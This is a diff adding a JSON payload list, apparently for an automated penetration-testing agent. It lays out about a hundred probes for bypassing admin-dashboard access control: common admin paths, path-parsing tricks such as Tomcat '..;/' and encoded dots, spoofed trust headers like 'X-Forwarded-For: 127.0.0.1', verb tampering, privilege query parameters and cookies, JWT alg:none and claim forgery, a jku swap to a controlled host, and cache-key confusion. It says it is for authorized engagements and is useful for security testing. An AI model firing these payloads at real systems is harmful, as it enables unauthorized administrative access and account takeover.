@@ -1,0 +1,532 @@
+{
+ "class": "dashboard_bypass",
+ "order": "reachability-first",
+ "note": "Admin-dashboard access-control bypass ladder (authorized engagements only). Workflow: recon discovers the real dashboard route(s) (rev_js_mine role gates, proxy history) -> replace {ADMIN_PATH}/{ADMIN_PATH_TAIL}/{TARGET}; authenticate your LOW-priv canary via atap and capture {COOKIE_NAME}/{JWT_TOKEN} from YOUR OWN session; {CANARY_HOST} = an OOB host you control (oob_register). Run default_path reachability first, then path_confusion, trust_header, verb_tamper, role_param, cookie_flip, jwt_template, cache_route. One variable per probe; every response diffed with res_diff against the authenticated-200 baseline AND the anonymous-403 baseline; confirmed gates go through validate_finding. Normal traffic volume — this is access-control testing, not control evasion: no IP rotation, no rate-limit evasion. Object-level authz (IDOR/mass-assignment) lives in access_control.json; tenant switching in cross_tenant.json.",
+ "payloads": [
+  {
+   "id": "default_path::01",
+   "vector": "GET /admin",
+   "note": "unauthenticated reachability probe — generic admin root; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::02",
+   "vector": "GET /admin/",
+   "note": "unauthenticated reachability probe — trailing-slash variant; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::03",
+   "vector": "GET /admin/dashboard",
+   "note": "unauthenticated reachability probe — classic dashboard route; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::04",
+   "vector": "GET /dashboard",
+   "note": "unauthenticated reachability probe — user-facing dashboard; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::05",
+   "vector": "GET /dashboard/admin",
+   "note": "unauthenticated reachability probe — nested admin dashboard; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::06",
+   "vector": "GET /administrator",
+   "note": "unauthenticated reachability probe — Joomla-style panel; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::07",
+   "vector": "GET /wp-admin/",
+   "note": "unauthenticated reachability probe — WordPress admin; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::08",
+   "vector": "GET /manager/html",
+   "note": "unauthenticated reachability probe — Tomcat manager; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::09",
+   "vector": "GET /admin.php",
+   "note": "unauthenticated reachability probe — flat PHP panel; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::10",
+   "vector": "GET /Admin",
+   "note": "unauthenticated reachability probe — case variant; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::11",
+   "vector": "GET /ADMIN",
+   "note": "unauthenticated reachability probe — upper-case variant; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::12",
+   "vector": "GET /admin/login",
+   "note": "unauthenticated reachability probe — admin login behind gate; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::13",
+   "vector": "GET /api/admin",
+   "note": "unauthenticated reachability probe — API admin surface; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::14",
+   "vector": "GET /console",
+   "note": "unauthenticated reachability probe — app console (Rails /actuator-ish); compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::15",
+   "vector": "GET /panel",
+   "note": "unauthenticated reachability probe — generic panel; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::16",
+   "vector": "GET /controlpanel",
+   "note": "unauthenticated reachability probe — generic control panel; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::17",
+   "vector": "GET /backoffice",
+   "note": "unauthenticated reachability probe — back-office; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::18",
+   "vector": "GET /staff",
+   "note": "unauthenticated reachability probe — staff area; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::19",
+   "vector": "GET /internal",
+   "note": "unauthenticated reachability probe — internal area; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::20",
+   "vector": "GET /adminpanel",
+   "note": "unauthenticated reachability probe — concatenated panel; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::21",
+   "vector": "GET /siteadmin",
+   "note": "unauthenticated reachability probe — site admin; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::22",
+   "vector": "GET /moderator",
+   "note": "unauthenticated reachability probe — moderator area; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::23",
+   "vector": "GET /user/admin",
+   "note": "unauthenticated reachability probe — user-scoped admin; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::24",
+   "vector": "GET /cpanel",
+   "note": "unauthenticated reachability probe — cPanel-style; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::25",
+   "vector": "GET /actuator",
+   "note": "unauthenticated reachability probe — Spring Boot actuator; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "default_path::26",
+   "vector": "GET /_next/data/admin",
+   "note": "unauthenticated reachability probe — Next.js data routes; compare status/length against the authenticated 200 baseline via res_diff"
+  },
+  {
+   "id": "path_confusion::01",
+   "vector": "GET //{ADMIN_PATH}",
+   "note": "parse-differential probe — double-slash prefix; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::02",
+   "vector": "GET /{ADMIN_PATH}/",
+   "note": "parse-differential probe — trailing slash; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::03",
+   "vector": "GET /./{ADMIN_PATH}",
+   "note": "parse-differential probe — dot segment; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::04",
+   "vector": "GET /;{ADMIN_PATH}",
+   "note": "parse-differential probe — leading semicolon (Jetty/proxy parse split); proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::05",
+   "vector": "GET /{ADMIN_PATH}..;/",
+   "note": "parse-differential probe — Tomcat ..;/ suffix; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::06",
+   "vector": "GET /{ADMIN_PATH}..;/index",
+   "note": "parse-differential probe — Tomcat ..;/ + index; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::07",
+   "vector": "GET /%2e/{ADMIN_PATH}",
+   "note": "parse-differential probe — encoded dot segment; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::08",
+   "vector": "GET /%2f{ADMIN_PATH}",
+   "note": "parse-differential probe — encoded slash prefix; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::09",
+   "vector": "GET /{ADMIN_PATH}%2f",
+   "note": "parse-differential probe — encoded trailing slash; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::10",
+   "vector": "GET /{ADMIN_PATH_CASE_ALT}",
+   "note": "parse-differential probe — case alternation (aDmIn / ADMIN — case-insensitive routing mismatch); proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::11",
+   "vector": "GET /{ADMIN_PATH}%20",
+   "note": "parse-differential probe — trailing space; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::12",
+   "vector": "GET /{ADMIN_PATH}%09",
+   "note": "parse-differential probe — trailing tab; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::13",
+   "vector": "GET /{ADMIN_PATH}.json",
+   "note": "parse-differential probe — static-suffix伪装 — proxy serves, backend routes; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::14",
+   "vector": "GET /{ADMIN_PATH};",
+   "note": "parse-differential probe — semicolon terminator; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::15",
+   "vector": "GET /{ADMIN_PATH}.",
+   "note": "parse-differential probe — trailing dot; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::16",
+   "vector": "GET /api/v1/{ADMIN_PATH_TAIL}",
+   "note": "parse-differential probe — API version downgrade; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::17",
+   "vector": "GET /api/v2/{ADMIN_PATH_TAIL}",
+   "note": "parse-differential probe — API version upgrade; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::18",
+   "vector": "GET /public/../{ADMIN_PATH}",
+   "note": "parse-differential probe — dot-dot through public route; proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "path_confusion::19",
+   "vector": "GET /{ADMIN_PATH}?next=",
+   "note": "parse-differential probe — query re-sort (cache/proxy key change); proxy may authorize, backend route (or vice versa); verdict via res_diff vs authenticated baseline"
+  },
+  {
+   "id": "trust_header::01",
+   "vector": "GET / + header [X-Original-URL: {ADMIN_PATH}]",
+   "note": "trust-header probe — nginx X-Original-URL trust; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::02",
+   "vector": "GET / + header [X-Rewrite-URL: {ADMIN_PATH}]",
+   "note": "trust-header probe — X-Rewrite-URL trust; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::03",
+   "vector": "GET / + header [X-Forwarded-Host: localhost]",
+   "note": "trust-header probe — vhost confusion; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::04",
+   "vector": "GET / + header [X-Host: localhost]",
+   "note": "trust-header probe — X-Host vhost override; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::05",
+   "vector": "GET / + header [X-HTTP-Host-Override: localhost]",
+   "note": "trust-header probe — Host override header trust; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::06",
+   "vector": "GET / + header [X-Forwarded-For: 127.0.0.1]",
+   "note": "trust-header probe — IP allowlist trust (loopback); send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::07",
+   "vector": "GET / + header [X-Real-IP: 127.0.0.1]",
+   "note": "trust-header probe — X-Real-IP allowlist trust; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::08",
+   "vector": "GET / + header [X-Originating-IP: 127.0.0.1]",
+   "note": "trust-header probe — X-Originating-IP trust; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::09",
+   "vector": "GET / + header [X-Remote-Addr: 127.0.0.1]",
+   "note": "trust-header probe — X-Remote-Addr trust; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::10",
+   "vector": "GET / + header [X-Client-IP: 127.0.0.1]",
+   "note": "trust-header probe — X-Client-IP trust; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::11",
+   "vector": "GET / + header [True-Client-IP: 127.0.0.1]",
+   "note": "trust-header probe — Akamai True-Client-IP trust; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::12",
+   "vector": "GET / + header [CF-Connecting-IP: 127.0.0.1]",
+   "note": "trust-header probe — Cloudflare connecting-IP trust; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::13",
+   "vector": "GET / + header [Fastly-Client-IP: 127.0.0.1]",
+   "note": "trust-header probe — Fastly client-IP trust; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::14",
+   "vector": "GET / + header [X-Custom-IP-Authorization: 127.0.0.1]",
+   "note": "trust-header probe — custom IP-authorization header (known wildcard pattern); send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::15",
+   "vector": "GET / + header [Referer: {TARGET}/admin]",
+   "note": "trust-header probe — referer-gated panel; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::16",
+   "vector": "GET / + header [X-Requested-With: XMLHttpRequest]",
+   "note": "trust-header probe — AJAX-only gate; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "trust_header::17",
+   "vector": "GET / + header [Origin: {TARGET}]",
+   "note": "trust-header probe — same-origin CORS gate; send to a benign path with the header carrying the dashboard route/IP; a 200 admin render = gate trusts client-supplied input"
+  },
+  {
+   "id": "verb_tamper::01",
+   "vector": "HEAD {ADMIN_PATH}",
+   "note": "verb-tamper probe — some frameworks authorize GET but route other verbs past the gate; compare with res_diff"
+  },
+  {
+   "id": "verb_tamper::02",
+   "vector": "POST {ADMIN_PATH}",
+   "note": "verb-tamper probe — some frameworks authorize GET but route other verbs past the gate; compare with res_diff"
+  },
+  {
+   "id": "verb_tamper::03",
+   "vector": "PUT {ADMIN_PATH}",
+   "note": "verb-tamper probe — some frameworks authorize GET but route other verbs past the gate; compare with res_diff"
+  },
+  {
+   "id": "verb_tamper::04",
+   "vector": "PATCH {ADMIN_PATH}",
+   "note": "verb-tamper probe — some frameworks authorize GET but route other verbs past the gate; compare with res_diff"
+  },
+  {
+   "id": "verb_tamper::05",
+   "vector": "OPTIONS {ADMIN_PATH}",
+   "note": "verb-tamper probe — some frameworks authorize GET but route other verbs past the gate; compare with res_diff"
+  },
+  {
+   "id": "verb_tamper::06",
+   "vector": "TRACE {ADMIN_PATH}",
+   "note": "verb-tamper probe — some frameworks authorize GET but route other verbs past the gate; compare with res_diff"
+  },
+  {
+   "id": "verb_tamper::07",
+   "vector": "PROPFIND {ADMIN_PATH}",
+   "note": "verb-tamper probe — some frameworks authorize GET but route other verbs past the gate; compare with res_diff"
+  },
+  {
+   "id": "verb_tamper::08",
+   "vector": "POST {ADMIN_PATH} + header [X-HTTP-Method-Override: GET]",
+   "note": "method-override trust — gate blocks POST body actions but override re-issues GET routing"
+  },
+  {
+   "id": "role_param::01",
+   "vector": "GET ?admin=true",
+   "note": "client-trusted flag — admin flag; body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "role_param::02",
+   "vector": "GET ?isAdmin=1",
+   "note": "client-trusted flag — isAdmin flag; body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "role_param::03",
+   "vector": "GET ?is_admin=true",
+   "note": "client-trusted flag — is_admin flag; body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "role_param::04",
+   "vector": "GET ?role=admin",
+   "note": "client-trusted flag — role param; body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "role_param::05",
+   "vector": "GET ?userRole=admin",
+   "note": "client-trusted flag — userRole param; body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "role_param::06",
+   "vector": "GET ?userType=admin",
+   "note": "client-trusted flag — userType param; body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "role_param::07",
+   "vector": "GET ?privilege=1",
+   "note": "client-trusted flag — privilege flag; body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "role_param::08",
+   "vector": "GET ?level=admin",
+   "note": "client-trusted flag — level param; body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "role_param::09",
+   "vector": "GET ?debug=1",
+   "note": "client-trusted flag — debug mode gate; body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "role_param::10",
+   "vector": "GET ?preview=true",
+   "note": "client-trusted flag — preview mode gate; body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "role_param::11",
+   "vector": "GET ?impersonate=1",
+   "note": "client-trusted flag — impersonation flag; body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "role_param::12",
+   "vector": "GET ?_=1712345678",
+   "note": "client-trusted flag — cache-bust on a cached denial (verifies the 403 is not stale cache); body-level role mass-assignment lives in access_control.json (class access_control)"
+  },
+  {
+   "id": "cookie_flip::01",
+   "vector": "Cookie: {COOKIE_NAME}=admin",
+   "note": "canary-session cookie template — flag→admin; {COOKIE_NAME} comes ONLY from recon of your own canary session (get_proxy_history / atap_get_session)"
+  },
+  {
+   "id": "cookie_flip::02",
+   "vector": "Cookie: {COOKIE_NAME}=true",
+   "note": "canary-session cookie template — flag→true; {COOKIE_NAME} comes ONLY from recon of your own canary session (get_proxy_history / atap_get_session)"
+  },
+  {
+   "id": "cookie_flip::03",
+   "vector": "Cookie: {COOKIE_NAME}=1",
+   "note": "canary-session cookie template — flag→1; {COOKIE_NAME} comes ONLY from recon of your own canary session (get_proxy_history / atap_get_session)"
+  },
+  {
+   "id": "cookie_flip::04",
+   "vector": "Cookie: {COOKIE_NAME}=false→true (bit-flip of observed value)",
+   "note": "canary-session cookie template — boolean flip; {COOKIE_NAME} comes ONLY from recon of your own canary session (get_proxy_history / atap_get_session)"
+  },
+  {
+   "id": "cookie_flip::05",
+   "vector": "Cookie: role=admin",
+   "note": "named-guess privilege cookie appended to your OWN canary session; never touch cookies you did not observe in canary traffic"
+  },
+  {
+   "id": "cookie_flip::06",
+   "vector": "Cookie: isAdmin=true",
+   "note": "named-guess privilege cookie appended to your OWN canary session; never touch cookies you did not observe in canary traffic"
+  },
+  {
+   "id": "cookie_flip::07",
+   "vector": "Cookie: is_admin=true",
+   "note": "named-guess privilege cookie appended to your OWN canary session; never touch cookies you did not observe in canary traffic"
+  },
+  {
+   "id": "cookie_flip::08",
+   "vector": "Cookie: admin=true",
+   "note": "named-guess privilege cookie appended to your OWN canary session; never touch cookies you did not observe in canary traffic"
+  },
+  {
+   "id": "cookie_flip::09",
+   "vector": "Cookie: user_role=admin",
+   "note": "named-guess privilege cookie appended to your OWN canary session; never touch cookies you did not observe in canary traffic"
+  },
+  {
+   "id": "cookie_flip::10",
+   "vector": "Cookie: userType=admin",
+   "note": "named-guess privilege cookie appended to your OWN canary session; never touch cookies you did not observe in canary traffic"
+  },
+  {
+   "id": "cookie_flip::11",
+   "vector": "Cookie: privilege=1",
+   "note": "named-guess privilege cookie appended to your OWN canary session; never touch cookies you did not observe in canary traffic"
+  },
+  {
+   "id": "cookie_flip::12",
+   "vector": "Cookie: level=admin",
+   "note": "named-guess privilege cookie appended to your OWN canary session; never touch cookies you did not observe in canary traffic"
+  },
+  {
+   "id": "cookie_flip::13",
+   "vector": "Cookie: group=admin",
+   "note": "named-guess privilege cookie appended to your OWN canary session; never touch cookies you did not observe in canary traffic"
+  },
+  {
+   "id": "jwt_template::01",
+   "vector": "header {\"alg\":\"none\"} + stripped signature",
+   "note": "alg:none downgrade — re-encode {JWT_TOKEN} with alg:none, empty signature; a 200 = signature never verified — ONLY with tokens minted to your own canary account (atap_get_session); never tamper third-party/user tokens; secrets stay report_only"
+  },
+  {
+   "id": "jwt_template::02",
+   "vector": "claims {\"role\":\"admin\"}",
+   "note": "claim flip on {JWT_TOKEN} without re-signing — tests server-side signature verification — ONLY with tokens minted to your own canary account (atap_get_session); never tamper third-party/user tokens; secrets stay report_only"
+  },
+  {
+   "id": "jwt_template::03",
+   "vector": "claims {\"isAdmin\":true} / {\"permissions\":[\"*\"]}",
+   "note": "privilege-claim flip set — same verification test as role flip — ONLY with tokens minted to your own canary account (atap_get_session); never tamper third-party/user tokens; secrets stay report_only"
+  },
+  {
+   "id": "jwt_template::04",
+   "vector": "header {\"kid\":\"../../dev/null\"}",
+   "note": "kid path template — key-confusion probe; report-only if the server errors revealing paths — ONLY with tokens minted to your own canary account (atap_get_session); never tamper third-party/user tokens; secrets stay report_only"
+  },
+  {
+   "id": "jwt_template::05",
+   "vector": "header {\"jku\":\"{CANARY_HOST}/jwks.json\"} / {\"iss\":\"{CANARY_HOST}\"}",
+   "note": "jku/iss swap — point key source at YOUR OWN canary host; if the server fetches it, you can sign valid admin tokens (finding candidate) — ONLY with tokens minted to your own canary account (atap_get_session); never tamper third-party/user tokens; secrets stay report_only"
+  },
+  {
+   "id": "cache_route::01",
+   "vector": "GET /nonexistent..;/{ADMIN_PATH_TAIL}",
+   "note": "cache/proxy key confusion — Tomcat ..;/ through unknown path; a cached admin render served to the anonymous canary = storeable authz bypass; validate twice (fresh cache + poisoned)"
+  },
+  {
+   "id": "cache_route::02",
+   "vector": "GET /{ADMIN_PATH};.js",
+   "note": "cache/proxy key confusion — semicolon + static suffix (cache-key vs route split); a cached admin render served to the anonymous canary = storeable authz bypass; validate twice (fresh cache + poisoned)"
+  },
+  {
+   "id": "cache_route::03",
+   "vector": "GET /{ADMIN_PATH};.css",
+   "note": "cache/proxy key confusion — semicolon + css suffix; a cached admin render served to the anonymous canary = storeable authz bypass; validate twice (fresh cache + poisoned)"
+  },
+  {
+   "id": "cache_route::04",
+   "vector": "GET /api/public/../{ADMIN_PATH}",
+   "note": "cache/proxy key confusion — dot-dot through API prefix; a cached admin render served to the anonymous canary = storeable authz bypass; validate twice (fresh cache + poisoned)"
+  },
+  {
+   "id": "cache_route::05",
+   "vector": "GET /{ADMIN_PATH}%3f",
+   "note": "cache/proxy key confusion — encoded question mark (cache key includes it, backend strips); a cached admin render served to the anonymous canary = storeable authz bypass; validate twice (fresh cache + poisoned)"
+  }
+ ]
+}
